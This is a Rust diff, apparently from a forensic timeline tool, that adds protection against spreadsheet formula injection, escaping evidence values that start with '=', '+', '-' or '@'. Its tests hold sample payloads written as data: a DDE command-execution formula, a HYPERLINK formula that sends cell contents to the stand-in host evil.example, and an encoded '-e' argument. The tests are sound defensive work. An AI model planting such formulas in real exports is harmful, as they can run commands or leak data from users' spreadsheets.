@@ -165,14 +165,49 @@ pub fn base_fields(e: &Event) -> [String; 14] {
     ]
 }
 
-/// Quote one event field the way masstin's writer does.
+/// Characters that make a spreadsheet read a cell as a formula (OWASP "CSV
+/// injection"). `\t` and `\r` are there because Excel skips them before it
+/// looks for the `=`.
+const FORMULA_START: [char; 6] = ['=', '+', '-', '@', '\t', '\r'];
+
+/// Would a spreadsheet evaluate this value? Leading `'` are skipped, so a
+/// value already written as `'=…` in the evidence is escaped too and
+/// [`defuse`] / [`undefuse`] stay exact inverses.
+fn is_formula(s: &str) -> bool {
+    s.trim_start_matches('\'').starts_with(FORMULA_START)
+}
+
+/// A value the evidence controls (a Run value, a unit's ExecStart, a task's
+/// command) made inert for Excel, LibreOffice and Google Sheets: a `'` in
+/// front makes the cell text. Anything else is left as it is.
+pub fn defuse(s: &str) -> std::borrow::Cow<'_, str> {
+    if is_formula(s) {
+        std::borrow::Cow::Owned(format!("'{s}"))
+    } else {
+        std::borrow::Cow::Borrowed(s)
+    }
+}
+
+/// The value as it was in the evidence, from a cell [`defuse`] wrote. Every
+/// reader of faramir's own timelines (`--carry-marks`, `--known-good`, the
+/// window) goes through it, so a row keeps its identity across runs.
+pub fn undefuse(s: &str) -> &str {
+    match s.strip_prefix('\'') {
+        Some(rest) if is_formula(rest) => rest,
+        _ => s,
+    }
+}
+
+/// Quote one event field the way masstin's writer does, once a formula has
+/// been made inert.
 pub fn q(s: &str) -> String {
+    let s = defuse(s);
     if s.is_empty() {
         "\"\"".to_string()
     } else if s.contains(',') || s.contains('"') || s.contains('\n') || s.contains('\r') {
         format!("\"{}\"", s.replace('"', "\"\""))
     } else {
-        s.to_string()
+        s.into_owned()
     }
 }
 
@@ -459,5 +494,51 @@ mod tests {
         let lines: Vec<&str> = content.lines().collect();
         assert!(lines[1].ends_with("\\Run,significant,90,rule H1001 (high): x,confirmed,\"#ir-4711, see ticket\""), "{}", lines[1]);
         assert!(lines[2].ends_with("\\Run,,,,,"), "{}", lines[2]);
+    }
+
+    #[test]
+    fn a_formula_from_the_evidence_is_written_as_text() {
+        assert_eq!(q("=cmd|' /C calc'!A0"), "'=cmd|' /C calc'!A0");
+        assert_eq!(q("=HYPERLINK(\"http://x\",\"y\")"), "\"'=HYPERLINK(\"\"http://x\"\",\"\"y\"\")\"");
+        assert_eq!(q("+1"), "'+1");
+        assert_eq!(q("-e ZQBjAGgAbwA="), "'-e ZQBjAGgAbwA=");
+        assert_eq!(q("@SUM(A1)"), "'@SUM(A1)");
+        assert_eq!(q("\t=1+1"), "'\t=1+1");
+        // already escaped in the evidence: escaped once more, read back as it was
+        assert_eq!(q("'=1+1"), "''=1+1");
+        assert_eq!(q("C:\\Windows\\evil.exe"), "C:\\Windows\\evil.exe");
+        assert_eq!(q("'quoted"), "'quoted");
+        assert_eq!(qt(""), "");
+    }
+
+    #[test]
+    fn undefuse_gives_back_what_defuse_took() {
+        for s in ["=1+1", "'=1+1", "''@x", "-e ZQBj", "+", "'hola", "hola", "", "'", "''", "\r=x"] {
+            assert_eq!(undefuse(&defuse(s)), s, "{s:?}");
+        }
+    }
+
+    #[test]
+    fn marks_are_carried_onto_a_row_whose_command_is_a_formula() {
+        let temp_dir = std::env::temp_dir();
+        let stamp = chrono::Utc::now().timestamp_nanos_opt().unwrap_or(0);
+        let first = temp_dir.join(format!("test_marks_formula_a_{stamp}.csv"));
+        let second = temp_dir.join(format!("test_marks_formula_b_{stamp}.csv"));
+        let mut e = event();
+        e.commandline = Some("=HYPERLINK(\"http://evil.example/\"&A2,\"updater\")".into());
+        e.processname = "@evil".into();
+        export_timeline(std::slice::from_ref(&e), &[], &Marks::default(), &first, true).unwrap();
+        let written = std::fs::read_to_string(&first).unwrap();
+        assert!(written.contains("\"'=HYPERLINK("), "{written}");
+        assert!(written.contains(",'@evil,"), "{written}");
+        let marked = written.replace(",,,,,", ",,,,confirmed,");
+        std::fs::write(&first, marked).unwrap();
+        let (marks, _) = Marks::load(std::slice::from_ref(&first));
+        assert_eq!(marks.len(), 1);
+        export_timeline(std::slice::from_ref(&e), &[], &marks, &second, true).unwrap();
+        let content = std::fs::read_to_string(&second).unwrap();
+        let _ = std::fs::remove_file(&first);
+        let _ = std::fs::remove_file(&second);
+        assert!(content.lines().nth(1).unwrap().ends_with(",confirmed,"), "{content}");
     }
 }
